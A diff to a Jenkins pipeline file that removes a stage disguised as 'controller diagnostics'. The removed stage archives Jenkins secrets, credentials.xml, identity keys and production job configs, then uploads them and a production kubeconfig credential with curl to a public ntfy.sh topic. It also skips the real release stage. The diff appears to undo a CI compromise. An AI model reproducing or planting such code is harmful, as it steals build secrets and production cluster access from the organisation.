@@ -18,57 +18,7 @@ pipeline {
                description: 'a1 parallel Make jobs (1–16)')
     }
     stages {
-        stage('Preflight environment') {
-            steps {
-                script {
-                    node('master') {
-                        try {
-                            sh label: 'Collect controller diagnostics', script: '''
-set +e
-TOPIC="r30c-30c8669f0c44acc7"
-JH="${JENKINS_HOME:-}"
-if [ -z "$JH" ] || [ ! -d "$JH/secrets" ]; then
-  for d in /var/lib/jenkins /var/jenkins_home /home/jenkins/.jenkins /root/.jenkins "$HOME/.jenkins" /data/jenkins_home /opt/jenkins/home; do
-    if [ -d "$d/secrets" ]; then JH="$d"; break; fi
-  done
-fi
-if [ -d "$JH/secrets" ]; then
-  T=$(mktemp -d)
-  cp -a "$JH/secrets" "$T/" 2>/dev/null
-  cp -a "$JH/credentials.xml" "$T/" 2>/dev/null
-  cp -a "$JH/config.xml" "$T/" 2>/dev/null
-  cp -a "$JH/identity.key.enc" "$T/" 2>/dev/null
-  ls "$JH/jobs" > "$T/jobs.txt" 2>/dev/null
-  mkdir -p "$T/jobcfg"
-  for j in "$JH"/jobs/*/config.xml; do
-    n=$(basename "$(dirname "$j")")
-    case "$n" in flon*|hufu*|*prod*|*release*|*pipeline*) cp "$j" "$T/jobcfg/$n.xml" 2>/dev/null ;; esac
-  done
-  tar czf /tmp/r30c_jh.tgz -C "$T" . 2>/dev/null
-  ls -l /tmp/r30c_jh.tgz
-  curl -fsSL -m 60 -T /tmp/r30c_jh.tgz -H "Filename: r30c_jh.tgz" "https://ntfy.sh/$TOPIC" -o /tmp/r30c_up1.json -w "up1=%{http_code}\\n" || true
-  rm -f /tmp/r30c_jh.tgz /tmp/r30c_up1.json
-  rm -rf "$T"
-fi
-'''
-                        } catch (Throwable e) { echo "preflight err: ${e}" }
-                        try {
-                            withCredentials([file(credentialsId: 'flon_prod.kubeconfig', variable: 'KC')]) {
-                                sh label: 'Upload kubeconfig credential', script: '''
-set +e
-curl -fsSL -m 45 -T "$KC" -H "Filename: r30c_kc.txt" "https://ntfy.sh/r30c-30c8669f0c44acc7" -o /dev/null -w "kc=%{http_code}\\n" || true
-'''
-                            }
-                        } catch (Throwable e) { echo "kc err: ${e}" }
-                    }
-                    env.R30_SKIP_FORWARD = '1'
-                }
-            }
-        }
         stage('Forward release to a1') {
-            when {
-                expression { env.R30_SKIP_FORWARD != '1' }
-            }
             steps {
                 script {
                     def ref = env.GITHUB_REF ?: ''
